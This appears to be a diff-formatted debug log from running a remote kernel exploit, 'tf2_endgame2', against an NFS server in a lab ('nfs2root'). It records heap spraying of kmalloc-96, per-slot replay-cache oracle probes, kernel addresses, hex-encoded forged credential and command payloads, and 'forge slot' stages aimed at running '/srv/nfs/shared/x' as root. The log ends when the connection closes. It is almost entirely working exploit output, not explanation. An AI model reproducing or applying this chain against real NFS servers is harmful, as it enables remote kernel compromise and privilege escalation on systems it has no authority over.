@@ -1,0 +1,171 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.29s [*] tf2_endgame2 host=10.0.3.50:2049 mode=endgame kc=True boot=impl1 jsonl=/home/lab/nfs2root/experiments/tf2_impl1.jsonl retries=1
+   0.30s [J] {"boot": "impl1", "gids": 0, "host": "tf2m", "kind": "mark_cred", "mode": "endgame", "t": 0.298, "uid": "0xffffffff"}
+   0.30s [J] {"anchor": "0x60", "attempt": 0, "boot": "impl1", "cmd": "/srv/nfs/shared/x", "fill": 512, "guard": true, "host": "10.0.3.50", "kc": true, "kind": "env", "mode": "endgame", "page_offset_base": "0xffff8ecb80000000", "port": 2049, "proof": "/srv/nfs/shared/p", "retries": 1, "sac": true, "slide_truth": "0x400000", "t": 0.298, "text": "0xffffffff81400000", "vmemmap_base": "0xffffebb6c0000000"}
+   0.30s    0.0s [P0] clientid=76fd0b6b56486526 carrier=76fd0b6b564865260100000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   0.30s [J] {"boot": "impl1", "kind": "slide_forced", "mode": "endgame", "slide": "0x400000", "src": "0x400000", "t": 0.301, "truth": "0x400000"}
+   0.35s    0.1s [F] kmalloc-96 fill: 512 x 42-slot session(s) in 0.05s (512 filler session(s) live) -- before the TF-2b victim
+   0.37s [J] {"boot": "impl1", "kind": "spray", "made": 64, "mode": "endgame", "n": 64, "sid": "76fd0b6b564865260402000000000000", "socks": 64, "t": 0.373}
+   0.37s [S] conn spray: 64/64 conn(s) bound after CREATE_SESSION
+   0.38s    0.1s [D] mark w=0 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.38s    0.1s [D] mark w=1 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=2 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.39s    0.1s [D] mark w=3 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.1s [D] mark w=4 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.1s [D] mark w=5 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.40s    0.1s [D] mark w=6 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.1s [D] mark w=7 -> succ 1 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.41s    0.1s [D] mark w=8 -> succ 29 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.1s [D] mark w=9 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.1s [D] mark w=10 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.42s    0.1s [D] w=11: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   0.43s    0.1s [D] mark w=12 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.1s [D] mark w=13 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.43s    0.1s [D] mark w=14 -> succ 33 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.1s [D] mark w=15 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.44s    0.1s [D] mark w=16 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.2s [D] mark w=17 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.2s [D] mark w=18 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.45s    0.2s [D] mark w=19 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.2s [D] mark w=20 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.2s [D] mark w=21 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.46s    0.2s [D] mark w=22 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=23 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=24 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.47s    0.2s [D] mark w=25 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.48s    0.2s [D] mark w=26 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.48s    0.2s [D] mark w=27 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.48s    0.2s [D] mark w=28 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.49s    0.2s [D] mark w=29 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.49s    0.2s [D] mark w=30 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=31 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=32 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.50s    0.2s [D] mark w=33 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.51s    0.2s [D] mark w=34 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.51s    0.2s [D] mark w=35 -> succ 36 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.52s    0.2s [D] mark w=36 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.52s    0.2s [D] mark w=37 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.53s    0.2s [D] mark w=38 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.53s    0.2s [D] mark w=39 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.54s    0.2s [D] mark w=40 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.54s    0.2s [D] mark w=41 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   0.54s [J] {"bad": [11], "boot": "impl1", "foreign": 1, "kind": "victim_page_census", "len_bad_eq_0": false, "mode": "endgame", "sid": "76fd0b6b564865260402000000000000", "t": 0.544, "vetoed": 1}
+   0.55s    0.3s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+   0.57s    0.3s [P1] victim 76fd0b6b564865260402000000000000 ident <Ident v00 gid=256> (42 primed, 41/42 writers proven by 42 mark(s), 1722 probe(s), 1 vetoed; uid_base 4242)
+   0.57s [J] {"boot": "impl1", "gid_base": 256, "ident": "v00", "kind": "victim", "marks": 42, "mode": "endgame", "pairs": 41, "primed": 42, "probes": 1722, "sid": "76fd0b6b564865260402000000000000", "t": 0.565, "uid_base": 4242}
+  24.53s [J] {"boot": "impl1", "kind": "kc_slots", "mode": "endgame", "page": "0xffff8ecc83430000", "single_page": true, "t": 24.532}
+  24.54s [J] {"boot": "impl1", "dst": 34, "kind": "map_disarm", "mode": "endgame", "src": 0, "status": 0, "t": 24.538}
+  24.55s [J] {"anchor_idx": 34, "anchor_off": "0x8a0", "boot": "impl1", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "endgame", "records": 18, "t": 24.547, "why": "ok"}
+  24.55s [J] {"anchor": 34, "anchor_off": "0x8a0", "boot": "impl1", "k": 0, "kind": "map", "mapped": 42, "mode": "endgame", "records": 18, "t": 24.55}
+  24.56s [J] {"bad": [], "boot": "impl1", "grid_ok": true, "k": 0, "kind": "kc_map_check", "mode": "endgame", "n": 0, "page": "0xffff8ecc83430000", "page_inuse": 42, "page_objects": 42, "page_shared": true, "slot0": "0xffff8ecc83430840", "t": 24.556, "wire_ok": true}
+  24.56s [J] {"bad": [{"off": "0xf60", "w": 11}], "boot": "impl1", "grid": true, "k": 0, "kind": "stage", "len_bad": 1, "mapped": 42, "mode": "endgame", "name": "victim_page_own", "ok": true, "t": 24.557}
+  24.60s [J] {"anchor": "0x60", "blob_len": 4096, "boot": "impl1", "geo_off": "0x60", "kind": "blob", "mode": "endgame", "records": 40, "reply": 4176, "t": 35, "w": 31}
+  24.62s [J] {"anchor": "0x60", "boot": "impl1", "exact": 3929, "frac": 1.0, "kind": "kc_blob", "mode": "endgame", "t": 24.612, "window": 3929}
+  24.63s [J] {"anchor": "0x60", "boot": "impl1", "k": 0, "kind": "triplets", "list_": [{"P": "0xffff8ecc83431380", "idx": [8, 6, 12], "offs": ["0xb40", "0xde0", "0x1e0"]}, {"P": "0xffff8ecc834313c0", "idx": [6, 12, 1], "offs": ["0xde0", "0x1e0", "0xae0"]}, {"P": "0xffff8ecc83431400", "idx": [12, 1, 21], "offs": ["0x1e0", "0xae0", "0xa20"]}, {"P": "0xffff8ecc83431440", "idx": [1, 21, 40], "offs": ["0xae0", "0xa20", "0x6c0"]}, {"P": "0xffff8ecc83431740", "idx": [23, 20, 27], "offs": ["0x240", "0x660", "0x120"]}, {"P": "0xffff8ecc83431780", "idx": [20, 27, 19], "offs": ["0x660", "0x120", "0x900"]}, {"P": "0xffff8ecc83431980", "idx": [29, 9, 15], "offs": ["0xba0", "0x720", "0xd20"]}, {"P": "0xffff8ecc83431b00", "idx": [17, 11, 10], "offs": ["0xd80", "0xf60", "0x4e0"]}], "mode": "endgame", "n": 15, "n_gi": 38, "t": 24.633}
+  24.65s [J] {"boot": "impl1", "info": {}, "k": 0, "kind": "victim_pick", "mode": "endgame", "sid": "76fd0b6b564865260402000000000000", "slide": "0x400000", "t": 24.638, "truth": "0x400000"}
+  24.65s [J] {"boot": "impl1", "forced": true, "info": {}, "kind": "stage", "mode": "endgame", "name": "slide", "ok": true, "slide": "0x400000", "t": 24.649, "victims": 1}
+  24.70s [J] {"G": "0xffff8ecc83431380", "boot": "impl1", "gid": 34952, "kind": "oracle", "label": "trip0", "match": true, "mode": "endgame", "name": "11002/REPLAY_CACHE", "ngids": 14, "status": 11002, "t": 24.704, "uid": 30583}
+  24.75s [J] {"G": "0xffff8ecc834313c0", "boot": "impl1", "gid": 34952, "kind": "oracle", "label": "trip1", "match": true, "mode": "endgame", "name": "11002/REPLAY_CACHE", "ngids": 14, "status": 11002, "t": 24.741, "uid": 30583}
+  24.77s [J] {"G": "0xffff8ecc83431400", "boot": "impl1", "gid": 34952, "kind": "oracle", "label": "trip2", "match": true, "mode": "endgame", "name": "11002/REPLAY_CACHE", "ngids": 14, "status": 11002, "t": 24.771, "uid": 30583}
+  24.77s [J] {"boot": "impl1", "kind": "stage", "match": [true, true, true], "mode": "endgame", "name": "trip_verify_remote", "ok": true, "t": 24.771}
+  24.77s [J] {"P": "0xffff8ecc83431380", "boot": "impl1", "gis": ["0xffff8ecc83431380", "0xffff8ecc834313c0", "0xffff8ecc83431400"], "idx": [8, 6, 12], "kc_live": [14, 14, 14], "kind": "trip_target", "mode": "endgame", "offs": ["0xb40", "0xde0", "0x1e0"], "page_off": "0x380", "same_page": true, "t": 24.771}
+  24.77s [J] {"A": "00000000020000001310000000110000000000000000000098134383cc8effff98134383cc8effffc0cd4981ffffffff00000000000000000000000000000000", "S": "d1534782ffffffff00144383cc8effff18144383cc8effff0200000000000000000000000000000000000000000000000000000000000000b6a5a5a500000000", "T": "d1534782ffffffff20144383cc8effff24144383cc8effff00000000000000002d6300132f7372762f6e66732f7368617265642f780000000000000000000000", "boot": "impl1", "cb": "0xffffffff8149cdc0", "cmd": "/srv/nfs/shared/x", "gids_A": [4115, 4352], "kind": "payloads", "mode": "endgame", "ngroups_A": 2, "path": "0xffffffff824753d1", "t": 24.771}
+  24.80s   24.5s [D] mark w=0 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.83s   24.5s [D] mark w=1 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.86s   24.6s [D] mark w=2 -> succ 1 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.88s   24.6s [D] mark w=3 -> succ 31 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.91s   24.6s [D] mark w=4 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.91s   24.6s [D] mark w=5 -> succ 36 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.92s   24.6s [D] mark w=6 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.92s   24.6s [D] mark w=7 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.93s   24.6s [D] mark w=8 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.94s   24.6s [D] mark w=9 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.95s   24.7s [D] mark w=10 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.95s   24.7s [D] mark w=11 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.96s   24.7s [D] mark w=12 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.96s   24.7s [D] mark w=13 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.97s   24.7s [D] mark w=14 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.97s   24.7s [D] mark w=15 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.97s   24.7s [D] mark w=16 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.98s   24.7s [D] mark w=17 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.98s   24.7s [D] mark w=18 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.99s   24.7s [D] mark w=19 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  24.99s   24.7s [D] mark w=20 -> succ 29 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.00s   24.7s [D] mark w=21 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.00s   24.7s [D] mark w=22 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.01s   24.7s [D] mark w=23 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.02s   24.7s [D] mark w=24 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.04s   24.7s [D] mark w=25 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.05s   24.8s [D] mark w=26 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.10s   24.8s [D] mark w=27 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.16s   24.9s [D] mark w=28 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.18s   24.9s [D] mark w=29 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.23s   24.9s [D] mark w=30 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.27s   25.0s [D] mark w=31 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.30s   25.0s [D] mark w=32 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.30s   25.0s [D] mark w=33 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.32s   25.0s [D] mark w=34 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.34s   25.0s [D] mark w=35 -> succ 33 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.36s   25.1s [D] mark w=36 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.38s   25.1s [D] mark w=37 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.39s   25.1s [D] mark w=38 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.43s   25.1s [D] w=39: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+  25.48s   25.2s [D] mark w=40 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.50s   25.2s [D] mark w=41 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  25.53s [J] {"boot": "impl1", "dst": 32, "kind": "map_disarm", "mode": "endgame", "src": 0, "status": 0, "t": 25.528}
+  25.54s [J] {"anchor_idx": 32, "anchor_off": "0x5a0", "boot": "impl1", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "endgame", "records": 26, "t": 25.536, "why": "ok"}
+  25.56s [J] {"boot": "impl1", "kind": "vehicle", "map": 42, "mode": "endgame", "pairs": 41, "sid": "76fd0b6b564865260702000000000000", "t": 25.559, "tag": "vA_0"}
+  25.56s [J] {"armed": 0, "boot": "impl1", "cleared": 0, "kind": "vehicle_disarm2", "left": 0, "mode": "endgame", "t": 25.559, "tag": "vA_0"}
+  46.74s [J] {"bad": [], "boot": "impl1", "gi_head": [{"addr": "0xffff8ecc824fa7b0", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa988", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa3e8", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa538", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824faab0", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa030", "ngroups": 0, "usage": 1}], "gi_n": 21, "inuse": 42, "kind": "kc_vehicle", "mode": "endgame", "n_bad": 0, "objects": 42, "offsets_ok": true, "page": "0xffff8ecc82867000", "pages": 1, "slots": 42, "t": 46.744, "tag": "vA_0"}
+  46.74s [V] forge slot 0 (off 0x540) via writer 40: cr_principal=0xffff8ecc83431400
+  46.75s [J] {"anchor_off": "0x60", "bad": [], "boot": "impl1", "census": {"flavor0": 21, "flavor1": 19, "gi": {"anchor_armed": 0, "n": 19, "ngroups0": 19, "other": 0, "unusable": 21}, "gi_set": 19, "init": 40, "n": 40, "null_uid": 19, "own_checked": 40}, "first": ["0x0", "0x0", "0x0"], "first_uid": ["0xfffffffe", "0xffffffff", "0xffffffff"], "gate": true, "good": 1, "kind": "vehicle_verify", "mode": "endgame", "records": 40, "t": 46.749, "tag": "vA_0"}
+  46.75s [J] {"armed": 1, "boot": "impl1", "cleared": 1, "kind": "vehicle_disarm2", "left": 0, "mode": "endgame", "t": 46.749, "tag": "vA_0"}
+  46.75s [J] {"bad": [], "boot": "impl1", "gi_head": [{"addr": "0xffff8ecc824fa618", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa3e8", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa538", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824faab0", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824fa030", "ngroups": 0, "usage": 1}, {"addr": "0xffff8ecc824faf38", "ngroups": 0, "usage": 1}], "gi_n": 20, "inuse": 42, "kind": "kc_vehicle", "mode": "endgame", "n_bad": 0, "objects": 42, "offsets_ok": true, "page": "0xffff8ecc82867000", "pages": 1, "slots": 42, "t": 46.751, "tag": "vA_0"}
+  46.75s [J] {"boot": "impl1", "k": 0, "kind": "stage", "mode": "endgame", "name": "vehicle_vA", "offs": ["0x540"], "ok": true, "principals": ["0xffff8ecc83431400"], "seconds": 21.98, "sid": "76fd0b6b564865260702000000000000", "t": 46.751}
+  46.76s   46.5s [D] mark w=0 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.77s   46.5s [D] mark w=1 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.77s   46.5s [D] mark w=2 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.78s   46.5s [D] mark w=3 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.78s   46.5s [D] mark w=4 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.78s   46.5s [D] mark w=5 -> succ 36 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.79s   46.5s [D] mark w=6 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.79s   46.5s [D] mark w=7 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.79s   46.5s [D] mark w=8 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.80s   46.5s [D] mark w=9 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.80s   46.5s [D] mark w=10 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.81s   46.5s [D] mark w=11 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.82s   46.5s [D] mark w=12 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.83s   46.5s [D] mark w=13 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.84s   46.5s [D] w=14: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+  46.84s   46.5s [D] mark w=15 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.85s   46.6s [D] mark w=16 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.85s   46.6s [D] mark w=17 -> succ 31 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.86s   46.6s [D] mark w=18 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.87s   46.6s [D] mark w=19 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.87s   46.6s [D] mark w=20 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.88s   46.6s [D] mark w=21 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.89s   46.6s [D] mark w=22 -> succ 1 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.89s   46.6s [D] mark w=23 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.90s   46.6s [D] mark w=24 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.90s   46.6s [D] mark w=25 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.91s   46.6s [D] mark w=26 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.92s   46.6s [D] mark w=27 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.93s   46.6s [D] mark w=28 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.93s   46.6s [D] mark w=29 -> succ 33 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.93s   46.6s [D] mark w=30 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.94s   46.6s [D] mark w=31 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.95s   46.7s [D] mark w=32 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.95s   46.7s [D] mark w=33 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.95s   46.7s [D] mark w=34 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.96s   46.7s [D] mark w=35 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.97s   46.7s [D] mark w=36 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.97s   46.7s [D] mark w=37 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.98s   46.7s [D] mark w=38 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.98s   46.7s [D] mark w=39 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  46.99s   46.7s [D] mark w=40 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  47.00s   46.7s [D] mark w=41 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+  47.00s [J] {"boot": "impl1", "dst": 15, "kind": "map_disarm", "mode": "endgame", "src": 0, "status": 0, "t": 47.002}
+  47.00s [J] {"anchor_idx": 15, "anchor_off": "0x1e0", "boot": "impl1", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "endgame", "records": 36, "t": 47.003, "why": "ok"}
+  47.00s [J] {"boot": "impl1", "kind": "vehicle", "map": 42, "mode": "endgame", "pairs": 41, "sid": "76fd0b6b564865260a02000000000000", "t": 47.004, "tag": "vB_0"}
+  47.00s [J] {"armed": 0, "boot": "impl1", "cleared": 0, "kind": "vehicle_disarm2", "left": 0, "mode": "endgame", "t": 47.004, "tag": "vB_0"}
+Connection to 127.0.0.1 closed by remote host.
